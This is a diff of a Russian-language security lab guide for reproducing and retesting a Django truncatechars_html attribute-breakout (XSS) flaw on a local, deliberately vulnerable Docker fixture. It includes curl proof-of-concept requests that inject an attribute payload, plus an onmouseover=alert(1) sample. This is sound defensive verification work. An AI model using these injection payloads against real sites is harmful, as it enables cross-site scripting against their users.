@@ -149,6 +149,43 @@ x" onmouseover="alert(1)
 
 Если автоматический HTTP-маркер сработал, а браузерная проверка не выполнялась, результат формулируется как подтверждённый HTML-attribute breakout / потенциальный XSS, но не как доказанное выполнение JavaScript.
 
+### 5.1.1. Командная разведка и проверка версии
+
+```bash
+curl -sS -i http://127.0.0.1:8001/
+curl -sS http://127.0.0.1:8001/ | grep -Ein 'preview|truncate|description|comment|title'
+```
+
+Изолированный endpoint проверяет два upstream API Django. Он не доказывает, что пользовательский preview приложения вызывает эти API.
+
+На Docker-хосте:
+
+```powershell
+docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -c "import django; print('Django:', django.get_version())"
+```
+
+
+
+### 5.2.1. HTTP-проверка template filter
+
+```bash
+curl -sS --get --cookie reader.cookies --data-urlencode 'text=x" data-lab-xss="1' --data-urlencode 'limit=18' http://127.0.0.1:8001/_lab/cve/django-truncatechars-html/ -o lab12-filter.html
+grep -F '<div id="lab-preview" data-preview="x" data-lab-xss="1">' lab12-filter.html
+```
+
+
+
+### 5.2b.1. HTTP-проверка Truncator.chars(html=True)
+
+```bash
+curl -sS --get --cookie reader.cookies --data-urlencode 'text=x" data-lab-xss="1' --data-urlencode 'limit=18' --data-urlencode 'method=truncator' http://127.0.0.1:8001/_lab/cve/django-truncatechars-html/ -o lab12-truncator.html
+grep -F '<div id="lab-preview" data-preview="x" data-lab-xss="1">' lab12-truncator.html
+sha256sum lab12-filter.html lab12-truncator.html
+```
+
+Оба ответа на уязвимой версии должны содержать отдельный атрибут `data-lab-xss="1"`. Это inert DOM marker, не выполнение JavaScript. `Truncator.chars(html=True)` возвращает обычную строку; fixture отдельно применяет `mark_safe`, моделируя ошибочное доверие вызывающего к HTML-aware результату.
+
+
 ## 6. Whitebox-анализ
 
 1. Проверьте версию в контейнере:
@@ -213,7 +250,38 @@ docker compose -f compose.yaml -f compose.vulnerable.yaml up -d --build
 
 Закрытие LAB допускается только после фактического исправленного retest. Успешный CI на уязвимой версии подтверждает воспроизводимость дефекта, а не его устранение.
 
+### 9.1. Командный retest исправленной версии
+
+```powershell
+docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python scripts/security/verify_lab12_fixed_django.py
+curl.exe -sS -i --get --data-urlencode 'text=x" data-lab-xss="1' --data-urlencode 'limit=18' http://127.0.0.1:8000/_lab/cve/django-truncatechars-html/
+```
+
+Проверка должна подтвердить исправленную upstream-версию и отсутствие sibling-атрибута в обоих режимах. HTTP 404 на защищённом профиле подтверждает только изоляцию учебного маршрута.
+
+
 ## 10. Паспорт тест-кейса
+
+### Сбор данных и заполнение паспорта по фактическому прогону
+
+На Docker-хосте из корня checkout выполните:
+
+```powershell
+git branch --show-current
+git rev-parse HEAD
+Get-Date -Format o
+docker compose -f compose.yaml -f compose.vulnerable.yaml ps
+```
+
+`git branch --show-current` фиксирует ветку (ожидается `broken`); `git rev-parse HEAD` даёт commit SHA для поля «Объект / версия»; `Get-Date -Format o` фиксирует дату/часовой пояс; `docker compose ... ps` подтверждает состояние сервисов. В Kali из каталога с доказательствами выполните:
+
+```bash
+sha256sum lab12-filter.html lab12-truncator.html
+```
+
+`sha256sum` вычисляет хэш каждого сохранённого HTTP-артефакта. В паспорт перенесите точные URL/методы из команд, ожидаемый результат — из критерия этого LAB, фактический — только из полученных ответов, а статус «подтверждено» ставьте лишь после положительного и отрицательного контроля. В «Доказательства» укажите имена файлов, SHA-256 и timestamp; cookie jars, пароли и секреты не прикладывайте. CVSS не выводите автоматически из CWE/CVE: до оценки фактического воздействия используйте NOT_SCORED.
+
+
 
 | Поле | Значение |
 |---|---|
@@ -238,47 +306,3 @@ docker compose -f compose.yaml -f compose.vulnerable.yaml up -d --build
 - [Django security release от 2 декабря 2026 года: CVE-2026-115868](https://www.djangoproject.com/weblog/2026/dec/02/security-releases/) — описание затронутого фильтра, условия XSS, severity moderate и исправленные patch releases.
 - [CVE record CVE-2026-115868](https://www.cve.org/CVERecord?id=CVE-2026-115868) — CNA CVSS metrics: 6.1 (CVSS 3.1) и 5.1 (CVSS 4.0); vector и оценка относятся к upstream CVE, а не к локальному reader-only fixture.
 - [Официальный patch Django 6.1 для CVE-2026-115868](https://github.com/django/django/commit/7cf220a2486a7c5944893818bad9a6bbaebc48df) — экранирование финального text chunk и регрессионный тест.
-
-## Приложение A. Полное CLI-воспроизведение без shell-переменных
-
-### A.1 Разведка и версия Django
-
-```bash
-curl -sS -i http://127.0.0.1:8001/
-curl -sS http://127.0.0.1:8001/ | grep -Ein 'preview|truncate|description|comment|title'
-```
-
-Изолированный endpoint проверяет два upstream API Django. Он не доказывает, что пользовательский preview приложения вызывает эти API.
-
-На Docker-хосте:
-
-```powershell
-docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -c "import django; print('Django:', django.get_version())"
-```
-
-### A.2 Граничный PoC для truncatechars_html filter
-
-```bash
-curl -sS --get --cookie reader.cookies --data-urlencode 'text=x" data-lab-xss="1' --data-urlencode 'limit=18' http://127.0.0.1:8001/_lab/cve/django-truncatechars-html/ -o lab12-filter.html
-grep -F '<div id="lab-preview" data-preview="x" data-lab-xss="1">' lab12-filter.html
-```
-
-### A.3 Граничный PoC для Truncator.chars(html=True)
-
-```bash
-curl -sS --get --cookie reader.cookies --data-urlencode 'text=x" data-lab-xss="1' --data-urlencode 'limit=18' --data-urlencode 'method=truncator' http://127.0.0.1:8001/_lab/cve/django-truncatechars-html/ -o lab12-truncator.html
-grep -F '<div id="lab-preview" data-preview="x" data-lab-xss="1">' lab12-truncator.html
-sha256sum lab12-filter.html lab12-truncator.html
-```
-
-Оба ответа на уязвимой версии должны содержать отдельный атрибут `data-lab-xss="1"`. Это inert DOM marker, не выполнение JavaScript. `Truncator.chars(html=True)` возвращает обычную строку; fixture отдельно применяет `mark_safe`, моделируя ошибочное доверие вызывающего к HTML-aware результату.
-
-### A.4 Retest исправленной версии
-
-```powershell
-docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python scripts/security/verify_lab12_fixed_django.py
-curl.exe -sS -i --get --data-urlencode 'text=x" data-lab-xss="1' --data-urlencode 'limit=18' http://127.0.0.1:8000/_lab/cve/django-truncatechars-html/
-```
-
-Проверка должна подтвердить исправленную upstream-версию и отсутствие sibling-атрибута в обоих режимах. HTTP 404 на защищённом профиле подтверждает только изоляцию учебного маршрута.
-
